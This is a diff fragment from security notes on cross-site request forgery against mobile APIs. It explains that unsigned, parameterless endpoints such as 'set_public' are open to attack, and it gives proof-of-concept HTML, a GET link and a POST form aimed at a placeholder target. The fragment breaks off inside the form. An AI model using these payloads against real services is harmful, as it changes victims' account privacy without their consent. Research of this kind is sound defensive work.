@@ -22,11 +22,13 @@ Silent. SameSite often unset on mobile API cookies → session cookie auto-sent.
 Mobile APIs use request signing for parameter-bearing endpoints but skip signing for parameterless state-changing ones (`set_public`, `set_private`, `remove_profile_pic`).
 
 **GET-based (pre-fix):**
+
 ```html
 <a href="https://api.target.com/api/v1/accounts/set_public/">Click here</a>
 ```
 
 **POST-based (after fix bypasses GET → 405):**
+
 ```html
 <form method="POST" action="https://api.target.com/api/v1/accounts/set_public/" id="csrf">
   <input type="submit" value="Click me">
